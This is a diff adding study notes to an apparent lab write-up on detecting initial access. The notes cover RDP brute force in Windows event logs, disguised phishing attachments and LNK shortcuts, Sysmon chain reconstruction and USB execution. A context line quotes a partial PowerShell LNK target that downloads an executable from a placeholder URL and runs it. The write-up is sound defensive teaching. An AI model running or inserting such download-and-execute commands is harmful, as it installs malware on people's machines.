@@ -59,10 +59,20 @@ Group the ways attackers get in.
 
 ---
 
+### Key Learning
+
+- Two routes: **exposed services** and **user driven** methods
+
+---
+
 | Group | Technique |
 |------|-----------|
 | Exposed services | T1133 External Remote Services, T1190 Exploit Public-Facing Application |
 | User driven | T1566 Phishing, T1091 Replication Through Removable Media |
+
+---
+
+Exposed services are found by automated scanning within minutes of going online. User driven methods reach machines that are not exposed at all, because the person carries the payload in by opening or plugging in something.
 
 ---
 
@@ -84,10 +94,29 @@ The user performs the action for the attacker.
 
 ---
 
+### Insight
+
+> Not being internet facing does not make a laptop safe
+
+---
+
+### Common Struggles
+
+- Mixing up T1133 and T1190
+
+---
+
 ## Task 3: Initial Access via RDP
 
 **Room Objective:**  
 Detect a brute force against exposed RDP.
+
+---
+
+### Key Learning
+
+- Brute force shows as many 4625 events from outside
+- The breach is the 4624 that follows
 
 ---
 
@@ -99,6 +128,10 @@ The scenario: RDP exposed for weekend access with a weak Administrator password.
 4. Search Sysmon for that Logon ID to see what was run
 
 Log file: `RDP Case\RDP-Security.evtx`.
+
+---
+
+Bots try common names such as Administrator first. Once the successful type 10 logon is found, its Logon ID opens the rest of the story in Sysmon.
 
 ---
 
@@ -129,10 +162,29 @@ Read from the logon details of the attacker's session.
 
 ---
 
+### Insight
+
+> Exposed RDP with a weak password is a matter of time
+
+---
+
+### Common Struggles
+
+- Stopping at the brute force and not checking for success
+
+---
+
 ## Task 4: Initial Access via Phishing
 
 **Room Objective:**  
 See how attachments disguise themselves.
+
+---
+
+### Key Learning
+
+- Hidden extensions and shortcuts disguise execution
+- An LNK's Target field is the real command
 
 ---
 
@@ -145,6 +197,10 @@ powershell.exe -c ... DownloadFile(<url>, 'C:\ProgramData\r.exe'); start C:\Prog
 ```
 
 Check an LNK through Properties → Shortcut before trusting it.
+
+---
+
+The disguise works on what Windows shows the user. Turning on file extensions and checking shortcut properties removes most of the illusion.
 
 ---
 
@@ -175,10 +231,28 @@ An executable posing as a picture.
 
 ---
 
+### Insight
+
+> The icon is chosen by the attacker
+
+---
+
+### Common Struggles
+
+- Trusting `.com` because it looks like a web address
+
+---
+
 ## Task 5: Continuing Phishing Topic
 
 **Room Objective:**  
 Rebuild a phishing chain from Sysmon.
+
+---
+
+### Key Learning
+
+- Rebuild: browser, download, extract, execute, connect
 
 ---
 
@@ -190,6 +264,10 @@ Rebuild a phishing chain from Sysmon.
 | User runs the file (parent `explorer.exe`) | 1 |
 
 LNK launches leave little trace of the shortcut itself: it looks as if `explorer.exe` started PowerShell. The earlier file creation event in Downloads is what shows where it came from.
+
+---
+
+Sysmon records each step as a separate event, so the chain is assembled by file path and process ID.
 
 ---
 
@@ -229,10 +307,29 @@ DNS query made by that process.
 
 ---
 
+### Insight
+
+> The download event explains how an LNK arrived
+
+---
+
+### Common Struggles
+
+- Missing the extraction step between download and execution
+
+---
+
 ## Task 6: Initial Access via USB
 
 **Room Objective:**  
 Detect execution from removable media.
+
+---
+
+### Key Learning
+
+- Execution from a removable drive letter
+- Works without internet access
 
 ---
 
